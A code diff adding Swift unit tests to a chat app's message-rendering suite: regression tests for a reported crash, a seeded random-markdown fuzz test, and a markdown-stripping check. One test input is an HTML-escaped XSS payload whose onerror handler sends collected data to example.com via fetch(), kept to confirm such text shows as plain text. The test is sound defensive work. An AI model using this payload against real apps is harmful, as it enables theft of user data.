@@ -14,6 +14,10 @@ import XCTest
 final class MessageRenderingTests: XCTestCase {
     private var parser: MarkdownParser { ChatMessageFactory.markdownParser }
 
+    private var allParsers: [MarkdownParser] {
+        [ChatMessageFactory.markdownParser, ChatMessageFactory.markdownReplyParser, .forMessages()]
+    }
+
     // MARK: ADM links
 
     func test_simpleAddress_isLink() {
@@ -89,6 +93,49 @@ final class MessageRenderingTests: XCTestCase {
                 XCTAssertLessThan(Date().timeIntervalSince(start), 2, String(text.prefix(20)))
             }
         }
+    }
+
+    /// On September 6, 2026 such a message was sent to thousands of accounts. Version 3.10.1 crashed on "[String(a)"
+    /// every time when chats were loaded, so it was not possible to open the app.
+    func test_messageWithScript_isShownAsText() {
+        let texts = [
+            "[a)",
+            "[String(a)",
+            "&lt;img src=x onerror=&quot;(async()=>{try{var rows=(out||[]).map(function(r){return[String(r.name),"
+                + "Array.from(r.value)]});fetch('https://example.com?a=U3716604363012166999&d='+rows)}catch(e){}})();&quot;&gt;"
+        ]
+
+        for text in texts {
+            for parser in allParsers {
+                XCTAssertEqual(parser.parseMessage(text).string, text)
+                XCTAssertEqual(parser.parsePreview(text).string, text)
+            }
+
+            XCTAssertEqual(text.withoutMarkdown, text)
+        }
+    }
+
+    func test_randomMarkdown_doesNotCrash() {
+        let parts = [
+            "[", "]", "(", ")", "*", "**", "_", "__", "~~", "`", "```", "#", ">", "- ", "\\", "\n", " ", "a", "1234", "00d8",
+            "😀", "e\u{301}", "\u{0}", "\u{202E}", "adm:", "U3716604363012166999", "https://", "a.im/", "?address=", "&label=", "%", "📄2"
+        ]
+
+        // The same texts in every run
+        var state: UInt64 = 2026
+        let random: (Int) -> Int = { limit in
+            state = state &* 6_364_136_223_846_793_005 &+ 1_442_695_040_888_963_407
+            return Int((state >> 33) % UInt64(limit))
+        }
+
+        for _ in 0..<3_000 {
+            let text = (0...random(25)).map { _ in parts[random(parts.count)] }.joined()
+            allParsers.forEach { _ = $0.parseMessage(text) }
+        }
+    }
+
+    func test_plainText_hasNoMarkdown() {
+        XCTAssertEqual("**Hi**, [site](https://adamant.im/a_(b)) `code`".withoutMarkdown, "Hi, site code")
     }
 
     func test_longText_isShownWithoutFormatting() {
